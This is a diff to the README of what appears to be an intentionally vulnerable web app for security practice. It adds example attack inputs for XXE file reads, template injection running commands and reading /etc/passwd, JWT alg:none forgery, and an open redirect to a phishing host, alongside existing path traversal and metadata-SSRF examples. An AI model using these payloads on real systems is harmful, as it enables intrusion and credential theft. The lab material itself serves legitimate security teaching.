@@ -95,6 +95,10 @@ curl 'http://localhost:3000/api/run?file=shell.sh'
 | Path traversal / LFI | `GET /download?file=../../../../../etc/passwd` |
 | IDOR | `GET /api/users/1` → increment `id`; leaks `api_key`, `email`, `ssn` |
 | SSRF | `GET /api/fetch?url=http://169.254.169.254/latest/meta-data/` or `http://localhost:3000/admin-backup` |
+| XXE (file read + SSRF) | `POST /api/xml` body `<!DOCTYPE r [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><r>&xxe;</r>` |
+| SSTI → RCE | `GET /api/render?tmpl={{7*7}}` (→ 49), `{{exec('id')}}`, `{{read('/etc/passwd')}}` |
+| JWT alg:none bypass | `GET /api/profile?token=<forged alg:none admin token>` → admin panel leaks secrets |
+| Open redirect | `GET /go?next=https://evil.example/phish` → 302 anywhere |
 
 ---
 
@@ -129,5 +133,9 @@ src/
     download.rs      path traversal / LFI
     users.rs         IDOR
     fetch.rs         SSRF + disabled TLS verify
+    xxe.rs           XXE (external entity file read + SSRF)
+    ssti.rs          SSTI (template expression eval -> RCE)
+    jwt.rs           JWT alg:none signature bypass
+    redirect.rs      open redirect
     reset.rs         reset environment
 ```
